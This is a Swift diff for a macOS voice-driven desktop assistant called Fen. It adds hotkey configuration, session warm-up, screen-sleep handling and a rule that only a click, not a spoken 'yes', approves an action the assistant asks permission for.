+    struct Ask { let title: String, detail: String, answer: (Bool) -> Void; var spoken = false }
 
     var look = Look.load() { didSet { if look != oldValue { look.save() } } }
     private(set) var phase = Phase.rest
@@ -530,6 +639,7 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
     var hovering = false { didSet { if hovering { stir() } } }
     private(set) var gaze = CGSize.zero
     private(set) var dozing = false
+    var dark = false { didSet { if dark { nap?.cancel(); hobby = nil } else { stir() } } }  // the display is off
     private(set) var hobby: Hobby?
     /// Where the welcome guide has got to. Kept, so quitting halfway doesn't lose it.
     private(set) var tour = (UserDefaults.standard.object(forKey: "tour") as? Int).flatMap(Tour.init) {
@@ -554,12 +664,15 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
     private(set) var upset = false          // the last job didn't work out
     var work: Work { caption == "Thinking" ? .thinking : caption.hasPrefix("Looking") || caption.hasPrefix("Read") || caption.hasPrefix("Search") ? .looking : .doing }
     var shown = UserDefaults.standard.object(forKey: "shown") as? Bool ?? true { didSet { UserDefaults.standard.set(shown, forKey: "shown"); onShown() } }
+    var keys = Keys.load() { didSet { UserDefaults.standard.set(keys.rawValue, forKey: "keys"); onKeys() } }
+    @ObservationIgnored var onKeys: () -> Void = {}
     var sounds = Sound.on { didSet { Sound.on = sounds; Sound.done.play() } }
     @ObservationIgnored var onShown: () -> Void = {}
     @ObservationIgnored private var nap: Task<Void, Never>?
     @ObservationIgnored private var looked = Date.distantPast
     private var session: String?
     private var lastUsed = Date.now
+    private var stumbled = false            // the last request failed
     private var next: String?               // said while busy; runs afterwards
     private var job: Task<Void, Never>?
     private var idle: Task<Void, Never>?
@@ -588,6 +701,13 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
     }
     var busy: Bool { phase == .working || phase == .ask }
 
+    /// After a break, start fresh: old screens would only cost more and confuse.
+    private func freshen() { if Date.now.timeIntervalSince(lastUsed) > 600 { forget() } }
+    private func warmUp() {
+        guard brains.provider == .claude, brains.connected.contains(.claude), let model = brains.model else { return }
+        freshen()
+        Claude.warm(name: look.displayName, model: model, session: session)
+    }
     /// A new conversation: another model can't read the last one's.
     private func forget() { session = nil; memory = Memory(); brains.chatgpt.forget() }
 
@@ -602,7 +722,7 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
         nap?.cancel()
         if dozing { dozing = false }
         if hobby != nil { withAnimation(.spring(duration: 0.3)) { hobby = nil } }
-        guard tour == nil else { return }
+        guard tour == nil, !dark else { return }
         nap = Task {
             @MainActor func wait(_ seconds: Double) async -> Bool { try? await Task.sleep(for: .seconds(seconds)); let quiet = phase == .rest; return quiet && !Task.isCancelled }
             var last: Hobby?
@@ -640,6 +760,7 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
         show(.reply, text)
         job = Task {
             try? await Task.sleep(for: .seconds(max(2.2, Double(text.count) / 14)))
+            for _ in 0..<75 where guide.underMouse && !Task.isCancelled { try? await Task.sleep(for: .milliseconds(400)) } // still being read, or copied; half a minute at most
             guard !Task.isCancelled else { return }
             if tour == .go, !upset { tour = nil } // it worked, so there's nothing left to show
             show(listening ? .listening : .rest)
@@ -655,11 +776,13 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
         Sound.listen.play()
         voice.start()
         stayAwake()
+        if !busy { warmUp() }
     }
     func end() {
         if listening || busy { Sound.rest.play() }
         voice.stop()
         listening = false
+        Claude.cool()
         idle?.cancel()
         cancelJob()
         show(.rest)
@@ -686,18 +809,24 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
     func said(_ text: String) {
         let word = Self.plain(text)
         if phase == .ask, ["no", "nope", "deny", "don't", "don't do that", "no don't"].contains(word) { pending?.answer(false); return }
+        // Anyone in the room, or a video, could say yes. Only a click counts, so say so.
+        if phase == .ask, ["yes", "yeah", "yep", "ok", "okay", "sure", "allow", "allow it", "yes please", "go ahead", "do it", "send it", "yes send it", "yes do it"].contains(word) {
+            withAnimation(.spring(duration: 0.3)) { pending?.spoken = true }
+            return Sound.ask.play()
+        }
         if ["stop", "cancel", "never mind", "nevermind", "stop listening", "goodbye", "bye", "that's all"].contains(word) {
             guard busy else { return end() }
             cancelJob()
             return flash("Stopped")
         }
-        if busy { next = text } else { ask(text) }
+        guard busy else { return ask(text) }
+        next = [next, text].compactMap { $0 }.joined(separator: " ")
+        if phase == .working { show(.working, "Next: " + text) } // heard, and it'll get to it
     }
     func ask(_ text: String) {
-        job?.cancel()
-        if let opened = Shortcut.run(text) { Sound.done.play(); return flash(opened) }
-        // After a break, start fresh: old screens would only cost more and confuse.
-        if Date.now.timeIntervalSince(lastUsed) > 600 { forget() }
+        if busy { cancelJob() } else { job?.cancel() }
+        if let opened = Shortcut.run(text) { stopWatchingEscape(); Sound.done.play(); return flash(opened) }
+        freshen()
         lastUsed = .now
         show(.working, "Thinking")
         watchEscape()
@@ -707,19 +836,25 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
             var answer: String, ending = Sound.done
             do {
                 let hands = Hands(screen: screen, front: front, hiddenApps: { self.hiddenApps }, guide: guide, step: { self.show(.working, $0) }, approve: { await self.approve($0, $1) })
+                guard let model = brains.model else { throw Claude.Failure(message: "Choose a model in my menu first") }
                 if brains.provider == .claude {
-                    answer = try await Claude(name: look.displayName, model: brains.model ?? "sonnet", session: session, onSession: { self.session = $0 },
+                    answer = try await Claude(name: look.displayName, model: model, session: session, onSession: { self.session = $0 },
                                               onStep: { self.show(.working, $0) }, approve: { await self.approve($0, $1) }, hands: hands).run(text)
                 } else {
-                    guard let model = brains.model else { throw Claude.Failure(message: "Choose a model in my menu first") }
                     let agent = Agent(provider: brains.provider, model: model, name: look.displayName, memory: memory,
                                              onStep: { self.show(.working, $0) }, approve: { await self.approve($0, $1) }, hands: hands)
                     answer = brains.provider == .chatgpt ? try await brains.chatgpt.run(text, with: agent) : try await agent.run(text)
                 }
-            } catch { answer = (error as? Claude.Failure)?.message ?? "Something went wrong. Try again"; ending = .oops }
+                stumbled = false
+            } catch {
+                // Once can be the connection. Twice, and the conversation itself may be the trouble, so the next try starts a new one.
+                if !Task.isCancelled { if stumbled { forget() }; stumbled.toggle() }
+                answer = (error as? Claude.Failure)?.message ?? "Something went wrong. Try again"; ending = .oops
+            }
             guard !Task.isCancelled else { return }
             if listening { stayAwake() }
-            if let next { self.next = nil; return ask(next) }
+            if let next { self.next = nil; phase = .rest; return ask(next) }
+            if listening { warmUp() } // for what comes next
             ending.play()
             flash(answer, upset: ending == .oops)
         }
@@ -749,7 +884,7 @@ enum Phase: Equatable { case rest, listening, working, reply, ask }
         if !Task.isCancelled { show(.working, "Thinking") }
         return yes
     }
-    func hello() { flash("Hi, I’m \(look.displayName). Press ⌃ Space, then just talk.") }
+    func hello() { flash("Hi, I’m \(look.displayName). Press \(keys.rawValue), then just talk.") }
 }
 
 // MARK: - The dot
@@ -1115,7 +1250,7 @@ struct Bubble: View {
         case .rest:
             HStack(spacing: 7) {
                 Text("Talk").font(.system(size: 12.5, weight: .medium))
-                Text("⌃ Space").font(.system(size: 12.5)).foregroundStyle(.white.opacity(0.55))
+                Text(me.keys.rawValue).font(.system(size: 12.5)).foregroundStyle(.white.opacity(0.55))
             }
             .fixedSize().padding(.horizontal, 13).frame(height: 32)
         case .listening:
@@ -1135,7 +1270,7 @@ struct Bubble: View {
             }
             .padding(.leading, 14).padding(.trailing, 7).padding(.vertical, 7)
         case .reply:
-            words(me.caption).padding(.horizontal, 14).padding(.vertical, 10)
+            words(me.caption, cut: .tail).textSelection(.enabled).padding(.horizontal, 14).padding(.vertical, 10)
         case .ask:
             if let ask = me.pending {
                 VStack(alignment: .leading, spacing: 12) {
@@ -1150,14 +1285,16 @@ struct Bubble: View {
                         choice("Don’t", .white.opacity(0.13), .white) { ask.answer(false) }
                         choice("Allow", .white, ink) { ask.answer(true) }
                     }
+                    if ask.spoken { Text("To say yes, click Allow. A voice could be anyone’s.").font(.system(size: 11.5)).foregroundStyle(.white.opacity(0.65)).frame(maxWidth: .infinity) }
                 }
                 .padding(14).frame(width: 340)
             }
         }
     }
     private func lines(_ text: String) -> Int { text.split(separator: "\n", omittingEmptySubsequences: false).reduce(0) { $0 + 1 + $1.count / 41 } }
-    private func words(_ text: String) -> some View {
-        Text(text).font(.system(size: 13, weight: .medium)).lineSpacing(2).lineLimit(7).truncationMode(.head)
+    /// While you talk, the latest words matter most; in an answer, the first.
+    private func words(_ text: String, cut: Text.TruncationMode = .head) -> some View {
+        Text(text).font(.system(size: 13, weight: .medium)).lineSpacing(2).lineLimit(cut == .tail ? 14 : 7).truncationMode(cut)
             .frame(maxWidth: 300, alignment: .leading).fixedSize(horizontal: text.count < 42, vertical: true)
     }
     private var wave: some View {
@@ -1219,6 +1356,9 @@ final class BodyHost: NSHostingView<DotBody> {
         me.updates.watch { [weak self] in self?.me.tell($0) }
         place()
         NotificationCenter.default.addObserver(self, selector: #selector(place), name: NSApplication.didChangeScreenParametersNotification, object: nil)
+        for (name, off) in [(NSWorkspace.screensDidSleepNotification, true), (NSWorkspace.screensDidWakeNotification, false)] {
+            NSWorkspace.shared.notificationCenter.addObserver(forName: name, object: nil, queue: .main) { [weak self] _ in MainActor.assumeIsolated { self?.me.dark = off } }
+        }
         listenForHotKey()
         if !UserDefaults.standard.bool(forKey: "met") { // first launch: there's no window, so say hello
             UserDefaults.standard.set(true, forKey: "met")
@@ -1259,7 +1399,7 @@ final class BodyHost: NSHostingView<DotBody> {
     /// Hidden Fens still turn up when called.
     private func show() { for w in windows { if me.shown || me.phase != .rest || me.tour != nil || me.news != nil { w.orderFrontRegardless() } else { w.orderOut(nil) } } }
     private func hover() { me.watch(CGEvent(source: nil)?.location ?? .zero) }
-    /// ⌃Space from any app. A Carbon hot key needs no Accessibility permission.
+    /// Works from any app. A Carbon hot key needs no Accessibility permission.
     private func listenForHotKey() {
         var pressed = EventTypeSpec(eventClass: OSType(kEventClassKeyboard), eventKind: UInt32(kEventHotKeyPressed))
         InstallEventHandler(GetApplicationEventTarget(), { _, _, me in
@@ -1268,8 +1408,14 @@ final class BodyHost: NSHostingView<DotBody> {
             MainActor.assumeIsolated { app.me.toggle() }
             return noErr
         }, 1, &pressed, Unmanaged.passUnretained(self).toOpaque(), nil)
-        let status = RegisterEventHotKey(UInt32(kVK_Space), UInt32(controlKey), .init(signature: 0x444F5421, id: 1), GetApplicationEventTarget(), 0, &hotKey)
-        if status != noErr { NSLog("Fen: ⌃Space is taken by another app (%d)", status) }
+        me.onKeys = { [weak self] in self?.register() }
+        register()
+    }
+    private func register() {
+        if let hotKey { UnregisterEventHotKey(hotKey) }
+        hotKey = nil
+        let status = RegisterEventHotKey(UInt32(kVK_Space), UInt32(me.keys.modifiers), .init(signature: 0x444F5421, id: 1), GetApplicationEventTarget(), 0, &hotKey)
+        if status != noErr { NSLog("Fen: %@ is taken by another app (%d)", me.keys.rawValue, status) }
     }
 }
 
